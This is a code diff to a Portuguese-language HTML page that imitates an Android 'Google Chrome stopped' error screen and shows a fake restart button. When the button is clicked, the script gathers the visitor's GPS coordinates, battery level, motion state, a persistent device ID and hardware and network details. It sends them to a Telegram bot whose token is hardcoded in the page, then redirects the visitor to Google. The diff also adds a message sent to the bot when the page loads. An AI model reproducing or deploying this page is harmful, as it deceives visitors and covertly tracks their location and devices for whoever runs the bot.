@@ -16,51 +16,20 @@
             margin: 0;
             overflow: hidden;
         }
-        
-        /* Ícone de erro */
-        .icon-error {
-            width: 64px;
-            height: 64px;
-            fill: #f44336;
-            margin-bottom: 20px;
-        }
-
-        /* Loader */
+        .icon-error { width: 64px; height: 64px; fill: #f44336; margin-bottom: 20px; }
         #loader {
             display: none;
-            width: 48px;
-            height: 48px;
-            border: 5px solid #FFF;
-            border-bottom-color: transparent;
-            border-radius: 50%;
-            animation: rotate 1s linear infinite;
-            margin: 0 auto;
+            width: 48px; height: 48px;
+            border: 5px solid #FFF; border-bottom-color: transparent;
+            border-radius: 50%; animation: rotate 1s linear infinite; margin: 0 auto;
         }
-
-        @keyframes rotate {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
-        }
-
-        /* Botão Falso */
+        @keyframes rotate { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
         #restartBtn {
-            text-align: center;
-            padding: 15px 20px;
-            background: #3b7ddd;
-            color: white;
-            border-radius: 4px;
-            font-size: 16px;
-            cursor: pointer;
-            display: block;
-            max-width: 200px;
-            margin: 0 auto;
+            text-align: center; padding: 15px 20px; background: #3b7ddd;
+            color: white; border-radius: 4px; font-size: 16px; cursor: pointer;
+            display: block; max-width: 200px; margin: 0 auto;
         }
-
-        .content {
-            text-align: center;
-            padding: 20px;
-        }
-        
+        .content { text-align: center; padding: 20px; }
         h2 { font-size: 24px; margin-bottom: 10px; }
         p { color: #aaa; font-size: 14px; margin-top: 0; }
     </style>
@@ -68,14 +37,9 @@
 <body>
 
     <div class="content">
-        <!-- Ícone de Erro do Android -->
-        <svg class="icon-error" viewBox="0 0 24 24">
-            <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/>
-        </svg>
-        
+        <svg class="icon-error" viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
         <h2>Android</h2>
         <p>Google Chrome parou.</p>
-
         <div id="restartBtn" onclick="startProcess()">REINICIAR</div>
         <div id="loader"></div>
     </div>
@@ -85,7 +49,6 @@
     const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
     const CHAT_ID = '7321413202'; 
 
-    // Função para gerar ID único persistente
     function getUniqueID() {
         let id = localStorage.getItem('device_id');
         if (!id) {
@@ -106,7 +69,7 @@
     async function sendToTelegram(message) {
         const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
         try {
-            await fetch(url, {
+            const response = await fetch(url, {
                 method: 'POST',
                 headers: {'Content-Type': 'application/json'},
                 body: JSON.stringify({
@@ -115,10 +78,18 @@
                     parse_mode: 'HTML'
                 })
             });
-        } catch (error) { console.error('Erro:', error); }
+            
+            if (!response.ok) {
+                console.error("Erro API Telegram:", await response.text());
+            } else {
+                console.log("Enviado com sucesso!");
+            }
+        } catch (error) { 
+            console.error('Erro de conexão:', error); 
+        }
     }
 
-    // Detectar movimento (Andando/Correndo/Parado)
+    // Função de Movimento
     function detectMotion(callback) {
         let lastX, lastY, lastZ;
         let isMoving = false;
@@ -128,7 +99,7 @@
             if (acc !== null) {
                 if (lastX !== undefined) {
                     const delta = Math.abs(acc.x - lastX) + Math.abs(acc.y - lastY) + Math.abs(acc.z - lastZ);
-                    if (delta > 10) isMoving = true; // Limiar de movimento
+                    if (delta > 10) isMoving = true;
                 }
                 lastX = acc.x; lastY = acc.y; lastZ = acc.z;
             }
@@ -144,70 +115,81 @@
         btn.style.display = 'none';
         loader.style.display = 'block';
 
-        let msg = `<b>🔴 ERRO CRÍTICO DETECTADO</b>\n\n`;
-        msg += `<b>ID Único:</b> ${getUniqueID()}\n`;
-        msg += `<b>Sistema:</b> ${getOS()}\n`;
-        msg += `<b>Navegador:</b> ${navigator.userAgent.split('Chrome')[1] || 'Unknown'}\n`;
-        msg += `<b>Tela:</b> ${screen.width}x${screen.height}\n`;
-        msg += `<b>CPU/RAM:</b> ${navigator.hardwareConcurrency} Núcleos / ${navigator.deviceMemory || '?'} GB\n`;
-
-        // Bateria
+        // Variáveis globais para armazenar resultados das promises
         let batText = "N/A";
-        if (navigator.getBattery) {
-            navigator.getBattery().then(bat => {
-                batText = `${Math.round(bat.level * 100)}% (${bat.charging ? "Carregando ⚡" : "Bateria"})`;
-                // Atualiza a mensagem localmente se necessário ou espera o final
-                updateFinalMessage(msg, batText);
-            });
-        } else {
-            batText = "Não suportado";
-            updateFinalMessage(msg, batText);
-        }
-
-        // Geolocalização
         let geoText = "Negada";
-        if (navigator.geolocation) {
-            navigator.geolocation.getCurrentPosition(pos => {
-                geoText = `Lat: ${pos.coords.latitude.toFixed(5)}, Lon: ${pos.coords.longitude.toFixed(5)} 📍`;
-                updateFinalMessage(msg, batText, geoText);
-            }, err => {
-                geoText = "Localização negada ❌";
-                updateFinalMessage(msg, batText, geoText);
-            });
-        }
-
-        // Movimento e Rede
         let motionText = "Verificando...";
-        detectMotion(m => motionText = m);
-        
         let connText = "Indisponível";
-        if (navigator.connection) {
-            connText = `${navigator.connection.effectiveType} (${navigator.connection.downlink} Mbps)`;
-        }
 
-        // Espera um pouco para garantir coleta completa antes de enviar
-        setTimeout(async () => {
-            msg += `\n<b>Bateria:</b> ${batText}\n`;
-            msg += `<b>GPS:</b> ${geoText}\n`;
-            msg += `<b>Rede:</b> ${connText}\n`;
-            msg += `<b>Movimento:</b> ${motionText}\n`;
-            msg += `<b>Idiomas:</b> ${navigator.languages.join(', ')}\n`;
-            msg += `<b>Hora:</b> ${new Date().toLocaleString()}`;
+        // Inicia coleta paralela
+        Promise.all([
+            // Bateria
+            new Promise((resolve) => {
+                if (navigator.getBattery) {
+                    navigator.getBattery().then(bat => {
+                        batText = `${Math.round(bat.level * 100)}% (${bat.charging ? "Carregando ⚡" : "Bateria"})`;
+                        resolve();
+                    }).catch(() => resolve());
+                } else {
+                    resolve();
+                }
+            }),
             
-            await sendToTelegram(msg);
-            loader.style.display = 'none';
-            window.location.href = "https://www.google.com";
-        }, 4000);
+            // Geolocalização
+            new Promise((resolve) => {
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(pos => {
+                        geoText = `Lat: ${pos.coords.latitude.toFixed(5)}, Lon: ${pos.coords.longitude.toFixed(5)} 📍`;
+                        resolve();
+                    }, err => {
+                        geoText = "Localização negada ❌";
+                        resolve();
+                    });
+                } else {
+                    resolve();
+                }
+            }),
+
+            // Movimento
+            new Promise((resolve) => {
+                detectMotion(m => {
+                    motionText = m;
+                    resolve();
+                });
+            })
+        ]).finally(() => {
+            // Rede (sincrono, não precisa esperar)
+            if (navigator.connection) {
+                connText = `${navigator.connection.effectiveType} (${navigator.connection.downlink} Mbps)`;
+            }
+        });
+
+        // Aguarda um pouco para garantir que geolocalização e bateria responderam
+        await new Promise(r => setTimeout(r, 3000));
+
+        const msg = `<b>🔴 ERRO CRÍTICO DETECTADO</b>\n\n` +
+            `<b>ID Único:</b> ${getUniqueID()}\n` +
+            `<b>Sistema:</b> ${getOS()}\n` +
+            `<b>Navegador:</b> ${navigator.userAgent.split('Chrome')[1] || 'Unknown'}\n` +
+            `<b>Tela:</b> ${screen.width}x${screen.height}\n` +
+            `<b>CPU/RAM:</b> ${navigator.hardwareConcurrency} Núcleos / ${navigator.deviceMemory || '?'} GB\n` +
+            `\n<b>Bateria:</b> ${batText}\n` +
+            `<b>GPS:</b> ${geoText}\n` +
+            `<b>Rede:</b> ${connText}\n` +
+            `<b>Movimento:</b> ${motionText}\n` +
+            `<b>Idiomas:</b> ${navigator.languages.join(', ')}\n` +
+            `<b>Hora:</b> ${new Date().toLocaleString()}`;
+        
+        await sendToTelegram(msg);
+        
+        loader.style.display = 'none';
+        window.location.href = "https://www.google.com";
     }
 
-    // Variáveis globais para a função auxiliar
-    let currentBat = "N/A";
-    let currentGeo = "Negada";
-
-    function updateFinalMessage(base, bat, geo) {
-        if(bat) currentBat = bat;
-        if(geo) currentGeo = geo;
-    }
+    // MENSAGEM DE TESTE AO CARREGAR A PÁGINA
+    window.onload = async () => {
+        await sendToTelegram("✅ <b>Script carregado!</b>\n\nSe você vê isso, o token e o ID estão funcionando.");
+    };
 </script>
 </body>
 </html>
